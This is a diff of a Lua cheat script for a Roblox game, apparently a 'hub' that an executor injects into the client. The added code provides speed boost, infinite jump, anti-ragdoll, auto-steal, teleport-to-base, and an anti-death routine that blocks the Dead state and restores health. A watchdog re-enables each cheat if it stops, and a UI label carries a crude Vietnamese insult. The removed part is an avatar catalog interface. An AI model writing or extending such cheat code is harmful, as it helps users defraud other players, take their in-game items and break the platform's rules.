+ dim.Size = UDim2.new(1, 0, 1, 0)
+ dim.BackgroundColor3 = Color3.new(0, 0, 0)
+ dim.BackgroundTransparency = 0.45
+ dim.BorderSizePixel = 0
+ dim.ZIndex = 0
+ dim.Active = false
+ dim.Selectable = false
+ dim.Parent = Main
+ Instance.new("UICorner", bg).CornerRadius = UDim.new(0, 12)
+ for _, ch in ipairs(Main:GetChildren()) do
+ if ch ~= bg and ch.Name ~= "WallDim" and ch:IsA("GuiObject") then
+ if ch.ZIndex < 2 then ch.ZIndex = 2 end
+ end
+ end
+ end
+ bg.Image = asset
+ bg.ImageTransparency = math.clamp(tonumber(St.wallOpacity) or 0.12, 0, 0.85)
+ bg.Active = false
+ bg.Selectable = false
+ bg.ScaleType = Enum.ScaleType.Crop
+ bg.Visible = true
+ Main.BackgroundTransparency = 0.55
+ saveCfg()
+	end
+	applyWall()
+	for i, sign in ipairs({"-", "+"}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 30, 0, 28)
+ b.Position = UDim2.new(1, -72 + (i-1)*34, 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.Text = sign
+ b.TextColor3 = C.text
+ b.Font = Enum.Font.GothamBold
+ b.TextSize = 16
+ b.AutoButtonColor = true
+ b.Active = true
+ b.ZIndex = 3
+ b.Parent = wr
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 6)
+ local function step()
+ local n = #VIS_WALLS
+ if n < 1 then return end
+ St.wallIndex = (tonumber(St.wallIndex) or 1) + (sign == "+" and 1 or -1)
+ if St.wallIndex < 1 then St.wallIndex = n end
+ if St.wallIndex > n then St.wallIndex = 1 end
+ applyWall()
+ end
+ b.MouseButton1Click:Connect(step)
+ b.Activated:Connect(step)
+	end
+	-- V3 mode button in auto steal section
+	if pagePlayer then
+ -- add V3 option note via reusing stealVer
+	end
+end)
+
+-- Mini = circle combat when closed
+task.defer(function()
+	local miniGui = PlayerGui:FindFirstChild("ZenonetopHubFullMini")
+	local mini = miniGui and miniGui:FindFirstChildWhichIsA("TextButton")
+	if mini then
+ mini.Size = UDim2.new(0, 110, 0, 36)
+ mini.Text = "ZENONETOP"
+ mini.TextSize = 22
+ local c0 = mini:FindFirstChildOfClass("UICorner")
+ if c0 then c0.CornerRadius = UDim.new(0, 8) end
+	end
+	-- Title bar rectangle text
+	local mainGui = PlayerGui:FindFirstChild("ZenonetopHubFullMenu")
+	local main = mainGui and mainGui:FindFirstChild("Main")
+	if main then
+ local top = main:FindFirstChild("TopBar") or main:FindFirstChildWhichIsA("Frame")
+ if top then
+ for _, x in ipairs(top:GetDescendants()) do
+ if x:IsA("TextLabel") and (x.Text:find("VIS") or x.Text:find("Vis")) then
+ x.Text = "Free Sell La Tuat Ngu Lon"
+ end
+ end
+ end
+	end
+end)
+
+-- Watchdog: nếu toggle ON mà logic chết → ON lại
+if not _G._VisLogicWatchdog then
+	_G._VisLogicWatchdog = true
+	task.spawn(function()
+ while true do
+ task.wait(8)
+ pcall(function()
+ if St.speedOn then
+ local alive = false
+ if speedConnection then pcall(function() alive = speedConnection.Connected == true end) end
+ if not alive and startSpeedBoost then
+ speedConnection = nil
+ startSpeedBoost()
+ end
+ end
+ if St.infJump and InfJumpState and not InfJumpState.enabled then
+ if startInfJump then startInfJump() end
+ end
+ if St.antiRagdoll and AntiRagdollV2 and not AntiRagdollV2.Enabled then
+ if startAntiRagdoll then startAntiRagdoll() end
+ end
+ if St.autoSteal and _G.ZenonetopSyncAutoSteal then
+ pcall(_G.ZenonetopSyncAutoSteal)
+ end
+ end)
+ end
+	end)
+end
+
+print("[Free All Gear] Speed | InfJump Empire | RagdollTP | AutoSteal | Wallpaper | Control")
+
+
+-- Auto-save ALL settings every 3s — mọi vị trí + trạng thái đóng/mở + sizes (không bỏ sót)
+task.spawn(function()
+	while task.wait(3) do
+ pcall(function()
+ -- Main menu
+ if Main and Main.Parent then
+ St._mainPos = {Main.Position.X.Scale, Main.Position.X.Offset, Main.Position.Y.Scale, Main.Position.Y.Offset}
+ St.menuOpen = Main.Visible == true
+ end
+ -- Mini open button
+ local miniGui = PlayerGui:FindFirstChild("ZenonetopHubFullMini")
+ local mini = miniGui and miniGui:FindFirstChildWhichIsA("TextButton")
+ if mini then
+ St._miniPos = {mini.Position.X.Scale, mini.Position.X.Offset, mini.Position.Y.Scale, mini.Position.Y.Offset}
+ end
+ -- Mode bar
+ local mb = PlayerGui:FindFirstChild("ZenonetopHubModeBar")
+ if mb then
+ local f = mb:FindFirstChildWhichIsA("Frame")
+ if f then
+ St._modeBarPos = {f.Position.X.Scale, f.Position.X.Offset, f.Position.Y.Scale, f.Position.Y.Offset}
+ end
+ end
+ -- Action + Mode buttons: lưu POSITION của Frame holder (A_* / M_*), không phải TextButton
+ St._btnPos = St._btnPos or {}
+ local function snapHolders(gui)
+ if not gui then return end
+ for _, holder in ipairs(gui:GetChildren()) do
+ if holder:IsA("Frame") or holder:IsA("TextButton") then
+ local key = holder.Name
+ if key and (key:sub(1,2) == "A_" or key:sub(1,2) == "M_") then
+ St._btnPos[key] = {
+ holder.Position.X.Scale, holder.Position.X.Offset,
+ holder.Position.Y.Scale, holder.Position.Y.Offset,
+ holder.Size.X.Offset, holder.Size.Y.Offset
+ }
+ end
+ end
+ end
+ end
+ snapHolders(PlayerGui:FindFirstChild("ZenonetopHubActionButtons"))
+ snapHolders(PlayerGui:FindFirstChild("ZenonetopHubModeBar"))
+ -- Panel TP
+ local tp = PlayerGui:FindFirstChild("ZenonetopHubbTP")
+ if tp then
+ local m = tp:FindFirstChild("TPMain")
+ if m then
+ St._tpMainPos = {m.Position.X.Scale, m.Position.X.Offset, m.Position.Y.Scale, m.Position.Y.Offset}
+ St._tpMinimized = (m.Size.Y.Offset or 0) < 120
+ end
+ end
+ -- Auto Steal floating GUI pos if any
+ local asg = PlayerGui:FindFirstChild("ZenonetopAutoStealGui")
+ if asg then
+ local mf = asg:FindFirstChildWhichIsA("Frame")
+ if mf then
+ St._stealGuiPos = {mf.Position.X.Scale, mf.Position.X.Offset, mf.Position.Y.Scale, mf.Position.Y.Offset}
+ end
+ end
+ saveCfg() -- dump toàn bộ St
+ end)
+	end
+end)
+
+-- restore positions on load
+task.defer(function()
+	pcall(function()
+ if St._mainPos and Main then
+ Main.Position = UDim2.new(St._mainPos[1], St._mainPos[2], St._mainPos[3], St._mainPos[4])
+ end
+ local miniGui = PlayerGui:FindFirstChild("ZenonetopHubFullMini")
+ local mini = miniGui and miniGui:FindFirstChildWhichIsA("TextButton")
+ if mini and St._miniPos then
+ mini.Position = UDim2.new(St._miniPos[1], St._miniPos[2], St._miniPos[3], St._miniPos[4])
+ end
+	end)
+end)
+
+task.defer(function()
+	if St.menuOpen == false then
+ pcall(function()
+ Main.Visible = false
+ Mini.Visible = true
+ end)
+	end
+end)
+
+task.defer(function()
+	if not pageSet then return end
+	section(pageSet, "* — SENTRY BUTTON SIZE", 28)
+	local sr = row(pageSet, 36, 29)
+	local lbl = Instance.new("TextLabel")
+	lbl.Size = UDim2.new(0.5, 0, 1, 0)
+	lbl.BackgroundTransparency = 1
+	lbl.Text = "Sentry size"
+	lbl.TextColor3 = C.text
+	lbl.Font = Enum.Font.Gotham
+	lbl.TextSize = 12
+	lbl.TextXAlignment = Enum.TextXAlignment.Left
+	lbl.Position = UDim2.new(0, 8, 0, 0)
+	lbl.Parent = sr
+	local val = Instance.new("TextLabel")
+	val.Size = UDim2.new(0, 40, 1, 0)
+	val.Position = UDim2.new(1, -110, 0, 0)
+	val.BackgroundTransparency = 1
+	val.Text = tostring(St.btnSizes.sentry or 50)
+	val.TextColor3 = C.textDim
+	val.Font = Enum.Font.GothamBold
+	val.Parent = sr
+	for i, sign in ipairs({"-", "+"}) do
+ local b = Instance.new("TextButton")
+ b.Size = UDim2.new(0, 28, 0, 28)
+ b.Position = UDim2.new(1, -70 + (i-1)*32, 0.5, -14)
+ b.BackgroundColor3 = C.box
+ b.Text = sign
+ b.TextColor3 = C.text
+ b.Font = Enum.Font.GothamBold
+ b.Parent = sr
+ Instance.new("UICorner", b).CornerRadius = UDim.new(0, 6)
+ b.MouseButton1Click:Connect(function()
+ local cur = tonumber(St.btnSizes.sentry) or 50
+ cur = math.clamp(cur + (sign == "+" and 5 or -5), 20, 200)
+ St.btnSizes.sentry = cur
+ val.Text = tostring(cur)
+ if _G.ZenonetopUpdateMobileVisuals then
+ pcall(_G.ZenonetopUpdateMobileVisuals)
+ elseif _G.ZenonetopApplyMobile then
+ pcall(_G.ZenonetopApplyMobile)
+ end
+ saveCfg()
+ end)
+	end
+end)
+
+
+-- ============================================================
+-- PANEL TP STANDALONE (compact + rainbow border + markers)
+-- ============================================================
+task.spawn(function()
+	local SAVE_BASE, SAVE_PET = nil, nil
+	local function toVec(t)
+ if typeof(t) == "Vector3" then return t end
+ if type(t) == "table" then
+ local x,y,z = tonumber(t[1]) or tonumber(t.X), tonumber(t[2]) or tonumber(t.Y), tonumber(t[3]) or tonumber(t.Z)
+ if x and y and z then return Vector3.new(x,y,z) end
+ end
+ return nil
+	end
+	-- No nhớ base/pet giữa session — chỉ panel position
+	SAVE_BASE = nil
+	SAVE_PET = nil
+	St._saveBase = nil
+	St._savePet = nil
+	print("[TP] base/pet memory disabled (panel pos only)")
+	local DELAY_BASE = tonumber(St._delayBase) or 0.15
+	local DELAY_PET = tonumber(St._delayPet) or 0.15
+	local KEYBIND_TP = Enum.KeyCode.X
+	St._keyTP = "X"
+	local IS_TPING, panelLocked, MINIMIZE = false, false, St._tpMinimized == true
+	local MARK_BASE, MARK_PET = nil, nil
+
+	local function Marker(pos, col)
+ local p = Instance.new("Part")
+ p.Name = "ZenonetopTP_Marker"
+ p.Shape = Enum.PartType.Cylinder
+ p.Size = Vector3.new(0.35, 4, 4)
+ p.CFrame = CFrame.new(pos + Vector3.new(0, 0.2, 0)) * CFrame.Angles(0, 0, math.rad(90))
+ p.Anchored = true
+ p.CanCollide = false
+ p.Material = Enum.Material.Neon
+ p.Color = col
+ p.Transparency = 0.15
+ p.Parent = workspace
+ -- ring spin light
+ local light = Instance.new("PointLight", p)
+ light.Color = col
+ light.Brightness = 2
+ light.Range = 10
+ return p
+	end
+	local function clearMark(m)
+ if m then pcall(function() m:Destroy() end) end
+	end
+
+	local function SmoothTP(hrp, pos)
+ if not hrp or not pos then return end
+ pcall(function()
+ hrp.AssemblyLinearVelocity = Vector3.zero
+ hrp.CFrame = CFrame.new(pos + Vector3.new(0, 3, 0))
+ end)
+	end
+	local _chilliAntiDieToken = 0
+	local function enableChilliAntiDie(hum, char, duration)
+	    if not hum or not char then return function() end end
+	    _chilliAntiDieToken = _chilliAntiDieToken + 1
+	    local myToken = _chilliAntiDieToken
+	    local conns = {}
+	
+	    pcall(function()
+	        hum:SetStateEnabled(Enum.HumanoidStateType.Dead, false)
+	    end)
+	
+	    table.insert(conns, hum:GetPropertyChangedSignal("Health"):Connect(function()
+	        if myToken ~= _chilliAntiDieToken then return end
+	        if hum and hum.Parent and hum.Health < hum.MaxHealth then
+	            pcall(function() hum.Health = hum.MaxHealth end)
+	        end
+	    end))
+	
+	    local function onDied()
+	        if myToken ~= _chilliAntiDieToken then return end
+	        task.defer(function()
+	            if myToken ~= _chilliAntiDieToken then return end
+	            if hum and hum.Parent then
+	                pcall(function()
+	                    hum.Health = hum.MaxHealth
+	                    hum:ChangeState(Enum.HumanoidStateType.Running)
+	                end)
+	            end
+	        end)
+	    end
+	    table.insert(conns, hum.Died:Connect(onDied))
+	
+	    pcall(function()
+	        if char:GetAttribute("BreakJoints") ~= nil then
+	            char:SetAttribute("BreakJoints", false)
+	        end
+	    end)
+	
+	    local function disable()
+	        if myToken ~= _chilliAntiDieToken then return end
+	        _chilliAntiDieToken = _chilliAntiDieToken + 1
+	        for _, c in ipairs(conns) do pcall(function() c:Disconnect() end) end
+	        pcall(function()
+	            if hum and hum.Parent then
+	                hum:SetStateEnabled(Enum.HumanoidStateType.Dead, true)
+	            end
+	        end)
+	    end
+	
+	    if duration and duration > 0 then
+	        task.delay(duration, disable)
+	    end
+	    return disable
+	end
+	
+	local function getLandPos(targetPos, char, hrp, hum)
+	    local landY = targetPos.Y
+	    pcall(function()
+	        local ignore = {char}
+	        for _, p in ipairs(workspace:GetChildren()) do
+	            if p.Name == "SavePoint" then table.insert(ignore, p) end
+	        end
+	        local rayParams = RaycastParams.new()
+	        rayParams.FilterDescendantsInstances = ignore
+	        rayParams.FilterType = Enum.RaycastFilterType.Exclude
+	        local origin = Vector3.new(targetPos.X, math.max(targetPos.Y, 0) + 100, targetPos.Z)
+	        local hit = workspace:Raycast(origin, Vector3.new(0, -400, 0), rayParams)
+	        if hit then
+	            local offset = (hum and hum.HipHeight or 2) + ((hrp and hrp.Size.Y or 2) / 2)
+	            landY = hit.Position.Y + offset
+	        end
+	    end)
+	    return Vector3.new(targetPos.X, landY, targetPos.Z)
+	end
+	
+	
+	local function ChilliDrop(hrp, targetPos, char)
+    if not hrp or not targetPos then return end
+    char = char or LP.Character
+    if not char then return end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum or hum.Health <= 0 then return end
+
+    enableChilliAntiDie(hum, char, 1.2)
+    pcall(function() hum.Health = hum.MaxHealth end)
+
+    EquipFly(char)
+    task.wait(0.02)
+
+    local function stopVel()
+        pcall(function()
+            hrp.AssemblyLinearVelocity = Vector3.zero
+            hrp.AssemblyAngularVelocity = Vector3.zero
+        end)
     end
 
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-;(function()
-    local function new(class, props, kids)
-        local o = Instance.new(class)
-        for k, v in pairs(props or {}) do o[k] = v end
-        for _, c in ipairs(kids or {}) do c.Parent = o end
-        return o
-    end
-    local function corner(r) return new("UICorner", {CornerRadius = UDim.new(0, r)}) end
-    local function stroke(c, t, tr)
-        return new("UIStroke", {Color = c, Thickness = t or 1, Transparency = tr or 0,
-            ApplyStrokeMode = Enum.ApplyStrokeMode.Border})
-    end
-    local Q = TweenInfo.new(0.16, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
-    local function tw(o, ti, p)
-        if typeof(o) ~= "Instance" then return end
-        TweenService:Create(o, ti, p):Play()
-    end
-    local CAT_ACCENT = Color3.fromRGB(254, 254, 254)
-    local CAT_PANEL  = Color3.fromRGB(18, 18, 18)
-    local CAT_PANEL2 = Color3.fromRGB(32, 32, 32)
-    local CAT_CARD   = Color3.fromRGB(10, 10, 10)
-    local CAT_EDGE   = Color3.fromRGB(28, 28, 34)
-    local CAT_EDGE_H = Color3.fromRGB(48, 48, 56)
-    local CAT_DARK   = Color3.fromRGB(0, 0, 0)
-    local CAT_TEXT   = Color3.fromRGB(255, 255, 255)
-    local CAT_DIM    = Color3.fromRGB(150, 150, 155)
-    local function accent()
-        local a = _G._VexDuelsAccent
-        return (typeof(a) == "Color3") and a or CAT_ACCENT
+    -- 1) NHẤC BỔNG NHANH (Ace drop ascend rút ngắn)
+    local ASCEND_DUR = 0.08
+    local ASCEND_SPD = 180
+    local t0 = tick()
+    while tick() - t0 < ASCEND_DUR do
+        if not hrp or not hrp.Parent then return end
+        pcall(function()
+            local v = hrp.AssemblyLinearVelocity
+            hrp.AssemblyLinearVelocity = Vector3.new(v.X, ASCEND_SPD, v.Z)
+        end)
+        RS.Heartbeat:Wait()
     end
 
-    for _, root in ipairs({game:GetService("CoreGui"), LP:FindFirstChild("PlayerGui")}) do
-        if root then
-            local old = root:FindFirstChild("KawatanAvatarCatalog")
-            if old then pcall(function() old:Destroy() end) end
-        end
-    end
-
-    local gui = new("ScreenGui", {
-        Name = "KawatanAvatarCatalog", ResetOnSpawn = false, IgnoreGuiInset = true,
-        ZIndexBehavior = Enum.ZIndexBehavior.Sibling, DisplayOrder = 100001,
-    })
-    pcall(function() gui.Parent = (gethui and gethui()) or game:GetService("CoreGui") end)
-    if not gui.Parent then gui.Parent = LP:WaitForChild("PlayerGui") end
-    gui.Archivable = false
-    pcall(function() gui:SetAttribute("_VlonEProtected", true) end)
-
-    local compact = UIS.TouchEnabled and not UIS.KeyboardEnabled
-    local PANEL_W, PANEL_H = (compact and 424 or 616), (compact and 456 or 632)
-    local CELL_W, CELL_H = (compact and 126 or 190), (compact and 184 or 272)
-    local PAD_X, PAD_Y = (compact and 2 or 5), (compact and 3 or 6)
-    local SPIN_SPEED = 0.8
-    local CAM_DIST, CAM_HEIGHT = 9.6, 0.5
-    local HOVER_ZOOM = 0.86
-    local DOLLY_RESPONSE = 9
-
-    local backdrop = new("TextButton", {
-        Parent = gui, Name = "CatalogBackdrop", Size = UDim2.fromScale(1, 1),
-        BackgroundColor3 = Color3.fromRGB(0, 0, 0), BackgroundTransparency = 1,
-        Text = "", AutoButtonColor = false, BorderSizePixel = 0,
-        Visible = false, ZIndex = 200,
-    })
-
-    local panel = new("Frame", {
-        Parent = backdrop, Name = "CatalogPanel",
-        AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.fromScale(0.5, 0.5),
-        Size = UDim2.fromOffset(PANEL_W, PANEL_H),
-        BackgroundColor3 = CAT_PANEL, BorderSizePixel = 0,
-        Active = true, ZIndex = 201,
-    }, {corner(14)})
-    local panelEdge = stroke(accent(), 1.2, 0.55)
-    panelEdge.Parent = panel
-    local panelScale = new("UIScale", {Parent = panel, Scale = 1})
-    new("UIGradient", {Parent = panel, Rotation = 35,
-        Color = ColorSequence.new(CAT_PANEL, CAT_PANEL2)})
-
-    local head = new("Frame", {
-        Parent = panel, BackgroundTransparency = 1, Active = true,
-        Position = UDim2.fromOffset(14, 8), Size = UDim2.new(1, -28, 0, 46), ZIndex = 202,
-    })
-    new("TextLabel", {
-        Parent = head, Size = UDim2.new(1, -40, 0, 22), Position = UDim2.fromOffset(0, 2),
-        BackgroundTransparency = 1, Text = "AVATAR CATALOG", Font = Enum.Font.GothamBlack,
-        TextSize = compact and 16 or 18, TextColor3 = CAT_TEXT,
-        TextXAlignment = Enum.TextXAlignment.Left, ZIndex = 203,
-    })
-    local subtitle = new("TextLabel", {
-        Parent = head, Size = UDim2.new(1, -40, 0, 12), Position = UDim2.fromOffset(0, 24),
-        BackgroundTransparency = 1, Text = "PICK A SET", Font = Enum.Font.GothamBold,
-        TextSize = 9, TextColor3 = accent(), TextXAlignment = Enum.TextXAlignment.Left,
-        ZIndex = 203,
-    })
-    local closeBtn = new("TextButton", {
-        Parent = head, Name = "CloseCatalog", BackgroundTransparency = 1,
-        Text = "\u{00D7}", TextSize = 20, TextColor3 = CAT_TEXT,
-        Font = Enum.Font.GothamMedium, AutoButtonColor = false,
-        Position = UDim2.new(1, -30, 0, 2), Size = UDim2.fromOffset(30, 30), ZIndex = 204,
-    })
-
-    local scrolling = new("ScrollingFrame", {
-        Parent = panel, Name = "SetCards", BackgroundTransparency = 1, BorderSizePixel = 0,
-        Position = UDim2.fromOffset(14, 58), Size = UDim2.new(1, -28, 1, -72),
-        CanvasSize = UDim2.new(), ScrollBarThickness = 0, ZIndex = 202,
-    })
-    new("UIPadding", {Parent = scrolling,
-        PaddingTop = UDim.new(0, 5), PaddingBottom = UDim.new(0, 5),
-        PaddingLeft = UDim.new(0, 4), PaddingRight = UDim.new(0, 4)})
-    local grid = new("UIGridLayout", {
-        Parent = scrolling, CellSize = UDim2.fromOffset(CELL_W, CELL_H),
-        CellPadding = UDim2.fromOffset(PAD_X, PAD_Y),
-        HorizontalAlignment = Enum.HorizontalAlignment.Center,
-        SortOrder = Enum.SortOrder.LayoutOrder,
-    })
-    grid:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
-        scrolling.CanvasSize = UDim2.fromOffset(0, grid.AbsoluteContentSize.Y + 12)
+    -- 2) BAY THẲNG QUA điểm save (CFrame 1 lần, cao vừa để drop nhanh)
+    local airY = targetPos.Y + 16
+    stopVel()
+    pcall(function()
+        hrp.CFrame = CFrame.new(targetPos.X, airY, targetPos.Z)
+        hrp.AssemblyLinearVelocity = Vector3.new(0, -200, 0) -- bắt đầu đập ngay
     end)
 
-    local cards, shots = {}, {}
-    local built, catalogOpen = false, false
-    local panelDragging, panelDragEndedAt = false, 0
-    local refreshCards
-
-    local function dressPreview(rig, skin)
-        rig.PrimaryPart = rig:FindFirstChild("HumanoidRootPart") or rig.PrimaryPart
-        for _, object in ipairs(rig:GetDescendants()) do
-            if object:IsA("BasePart") then
-                object.CanCollide = false
-                object.CastShadow = false
-            elseif object:IsA("Script") or object:IsA("LocalScript") then
-                object:Destroy()
-            end
+    -- 3) DROP ĐẬP ĐẤT NGAY như Ace (raycast + snap, chờ tối đa rất ngắn)
+    local landY = targetPos.Y
+    pcall(function()
+        local ignore = {char}
+        for _, p in ipairs(workspace:GetChildren()) do
+            if p.Name == "SavePoint" then table.insert(ignore, p) end
         end
-        if skin.headless ~= false then
-            local rigHead = rig:FindFirstChild("Head")
-            if rigHead then
-                rigHead.Transparency = 1
-                for _, object in ipairs(rigHead:GetChildren()) do
-                    if object:IsA("Decal") or object:IsA("Texture") then object.Transparency = 1 end
-                end
-            end
+        local rayParams = RaycastParams.new()
+        rayParams.FilterDescendantsInstances = ignore
+        rayParams.FilterType = Enum.RaycastFilterType.Exclude
+        local origin = Vector3.new(targetPos.X, airY + 5, targetPos.Z)
+        local hit = workspace:Raycast(origin, Vector3.new(0, -400, 0), rayParams)
+        if hit then
+            local offset = (hum.HipHeight or 2) + (hrp.Size.Y / 2)
+            landY = hit.Position.Y + offset
         end
-        local mode = skin.korblox or "Off"
-        for _, entry in ipairs({{"Left", "Left Leg"}, {"Right", "Right Leg"}}) do
-            if mode == "Both" or mode == entry[1] then
-                local config = _G._RaVeKorbloxAssets and _G._RaVeKorbloxAssets[entry[2]]
-                local target = config and rig:FindFirstChild(config.targetBodyPart)
-                if target then
-                    for _, partName in ipairs(config.partsToHide) do
-                        local limb = rig:FindFirstChild(partName)
-                        if limb and limb:IsA("BasePart") then limb.Transparency = 1 end
-                    end
-                    local ok, objects = pcall(function() return game:GetObjects(config.id) end)
-                    local source = ok and objects and objects[1]
-                    local mesh = source and (source:IsA("BasePart") and source
-                        or source:FindFirstChildWhichIsA("BasePart", true))
-                    if mesh then
-                        mesh.CanCollide = false
-                        mesh.CastShadow = false
-                        mesh.CFrame = target.CFrame * (config.offset or CFrame.new())
-                        local weld = Instance.new("WeldConstraint")
-                        weld.Part0, weld.Part1, weld.Parent = target, mesh, mesh
-                        mesh.Parent = rig
-                    end
-                    if source and source ~= mesh and source.Parent ~= rig then
-                        pcall(function() source:Destroy() end)
-                    end
-                end
-            end
-        end
-    end
-
-    local function seatStrays(rig)
-        local root = rig:FindFirstChild("HumanoidRootPart")
-        if not root then return end
-        for _, accessory in ipairs(rig:GetChildren()) do
-            if accessory:IsA("Accessory") then
-                pcall(function()
-                    local handle = accessory:FindFirstChild("Handle")
-                    if not (handle and handle:IsA("BasePart")) then return end
-                    if (handle.Position - root.Position).Magnitude <= 8 then return end
-
-                    local handleAttachment = handle:FindFirstChildWhichIsA("Attachment")
-                    local bodyAttachment
-                    if handleAttachment then
-                        for _, object in ipairs(rig:GetDescendants()) do
-                            if object:IsA("Attachment") and object.Name == handleAttachment.Name
-                                and not object:IsDescendantOf(accessory) then
-                                bodyAttachment = object
-                                break
-                            end
-                        end
-                    end
-                    local bodyPart = bodyAttachment and bodyAttachment.Parent
-                    if bodyPart and bodyPart:IsA("BasePart") then
-                        handle.CFrame = bodyPart.CFrame * bodyAttachment.CFrame
-                            * handleAttachment.CFrame:Inverse()
-                    else
-                        local rigHead = rig:FindFirstChild("Head")
-                        if rigHead then handle.CFrame = rigHead.CFrame end
-                    end
-                end)
-            end
-        end
-    end
-
-    local function loadCard(setName, card)
-        task.spawn(function()
-            local description = _G._KawatanBuildSetDescription
-                and _G._KawatanBuildSetDescription(setName)
-            if not description then card.loading.Text = "N/A" return end
-            local rig
-            local ok = pcall(function()
-                rig = Players:CreateHumanoidModelFromDescriptionAsync(description, Enum.HumanoidRigType.R15)
-            end)
-            if not ok or not rig then
-                pcall(function()
-                    rig = Players:CreateHumanoidModelFromDescription(description, Enum.HumanoidRigType.R15)
-                end)
-            end
-            pcall(function() description:Destroy() end)
-            if not rig or not (rig:FindFirstChild("UpperTorso") or rig:FindFirstChild("Torso")) then
-                if rig then pcall(function() rig:Destroy() end) end
-                card.loading.Text = "N/A"
-                return
-            end
-
-            pcall(dressPreview, rig, _G._KawatanSkinSets[setName])
-            rig.Parent = card.world
-
-            task.wait()
-            pcall(seatStrays, rig)
-            for _, object in ipairs(rig:GetDescendants()) do
-                if object:IsA("BasePart") then object.Anchored = true end
-            end
-            pcall(function() rig:PivotTo(CFrame.new()) end)
-            card.shot.rig = rig
-            card.loading.Visible = false
-        end)
-    end
-
-    local function selectSet(name)
-        _G._KawatanSkinColor = name
-        if _G._KawatanOnSetPicked then
-            pcall(_G._KawatanOnSetPicked, name)
-        end
-        if refreshCards then refreshCards() end
-    end
-
-    for index, setName in ipairs(_G._KawatanSkinSetOrder or {}) do
-        local card = new("TextButton", {
-            Parent = scrolling, Name = setName .. "Preview", LayoutOrder = index,
-            BackgroundColor3 = CAT_CARD, BackgroundTransparency = 0,
-            BorderSizePixel = 0, Text = "", AutoButtonColor = false, ZIndex = 203,
-        }, {corner(10)})
-        local cardStroke = stroke(CAT_EDGE, 1, 0)
-        cardStroke.Parent = card
-
-        local viewport = new("ViewportFrame", {
-            Parent = card, Name = "AvatarPreview",
-            BackgroundColor3 = CAT_DARK, BackgroundTransparency = 0,
-            BorderSizePixel = 0, Position = UDim2.fromOffset(7, 7),
-            Size = UDim2.new(1, -14, 1, -34),
-            Ambient = Color3.fromRGB(255, 255, 255), LightColor = Color3.fromRGB(255, 255, 255),
-            LightDirection = Vector3.new(-0.25, -0.5, -0.83), ZIndex = 204,
-        }, {corner(8)})
-
-        local world = new("WorldModel", {Parent = viewport})
-        local camera = new("Camera", {Parent = viewport, FieldOfView = 42,
-            CFrame = CFrame.lookAt(Vector3.new(0, CAM_HEIGHT, CAM_DIST),
-                Vector3.new(0, CAM_HEIGHT, 0))})
-        viewport.CurrentCamera = camera
-
-        local loading = new("TextLabel", {
-            Parent = viewport, Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1,
-            Text = "LOADING", Font = Enum.Font.GothamBold, TextSize = 9,
-            TextColor3 = CAT_DIM, ZIndex = 205,
-        })
-
-        local label = new("TextLabel", {
-            Parent = card, Position = UDim2.new(0, 8, 1, -24),
-            Size = UDim2.new(1, -16, 0, 19), BackgroundTransparency = 1, Text = ((_G._KawatanSkinSets or {})[setName] or {}).displayName or tostring(setName):gsub("_", " "),
-            Font = Enum.Font.GothamBlack, TextSize = 10,
-            TextColor3 = CAT_DIM,
-            TextXAlignment = Enum.TextXAlignment.Center, ZIndex = 204,
-        })
-
-        local shot = {camera = camera, rig = nil, phase = index * 0.47,
-            distance = CAM_DIST, current = CAM_DIST, target = CAM_DIST}
-        shots[#shots + 1] = shot
-
-        card.Activated:Connect(function() selectSet(setName) end)
-        card.MouseEnter:Connect(function()
-            shot.target = shot.distance * HOVER_ZOOM
-            if _G._KawatanSkinColor ~= setName then
-                tw(cardStroke, Q, {Color = CAT_EDGE_H, Transparency = 0})
-                tw(label, Q, {TextColor3 = CAT_TEXT})
-            end
-        end)
-        card.MouseLeave:Connect(function()
-            shot.target = shot.distance
-            if refreshCards then refreshCards() end
-        end)
-
-        cards[setName] = {card = card, stroke = cardStroke, viewport = viewport,
-            world = world, camera = camera, label = label, loading = loading,
-            shot = shot}
-    end
-
-    refreshCards = function()
-        local live = accent()
-        panelEdge.Color = live
-        subtitle.TextColor3 = live
-        for setName, entry in pairs(cards) do
-            local on = setName == _G._KawatanSkinColor
-            tw(entry.stroke, Q, {
-                Color = on and live or CAT_EDGE,
-                Thickness = on and 2 or 1, Transparency = 0,
-            })
-            tw(entry.label, Q, {TextColor3 = on and CAT_TEXT or CAT_DIM})
-        end
-    end
-    refreshCards()
-    _G._KawatanRefreshGalleryCards = refreshCards
-
-    local elapsed = 0
-    hubConnect(RunService.RenderStepped, LPH_NO_VIRTUALIZE(function(dt)
-        if not catalogOpen then return end
-        elapsed = elapsed + dt
-        local ease = math.min(dt * DOLLY_RESPONSE, 1)
-        for _, shot in ipairs(shots) do
-            if shot.rig and shot.rig.Parent then
-                local breath = math.cos(elapsed * 3 + shot.phase) * 0.035
-                pcall(function()
-                    shot.rig:PivotTo(CFrame.new(0, breath, 0)
-                        * CFrame.Angles(0, math.pi + elapsed * SPIN_SPEED + shot.phase, 0))
-                end)
-            end
-            if shot.camera.Parent then
-                shot.current = shot.current + (shot.target - shot.current) * ease
-                shot.camera.CFrame = CFrame.lookAt(
-                    Vector3.new(0, CAM_HEIGHT, shot.current), Vector3.new(0, CAM_HEIGHT, 0))
-            end
-        end
-    end))
-
-    local function closeCatalog()
-        catalogOpen = false
-        tw(backdrop, Q, {BackgroundTransparency = 1})
-        tw(panelScale, TweenInfo.new(0.14, Enum.EasingStyle.Quad, Enum.EasingDirection.In),
-            {Scale = 0.9})
-        task.delay(0.16, function()
-            if not catalogOpen then backdrop.Visible = false end
-        end)
-    end
-
-    _G._KawatanOpenSkinGallery = function()
-        catalogOpen = true
-        refreshCards()
-        for _, shot in ipairs(shots) do shot.target = shot.distance end
-        backdrop.Visible = true
-        backdrop.BackgroundTransparency = 1
-        panelScale.Scale = 0.9
-        tw(backdrop, TweenInfo.new(0.2), {BackgroundTransparency = 0.42})
-        tw(panelScale, TweenInfo.new(0.3, Enum.EasingStyle.Back, Enum.EasingDirection.Out),
-            {Scale = 1})
-        if built then return end
-        built = true
-        task.spawn(function()
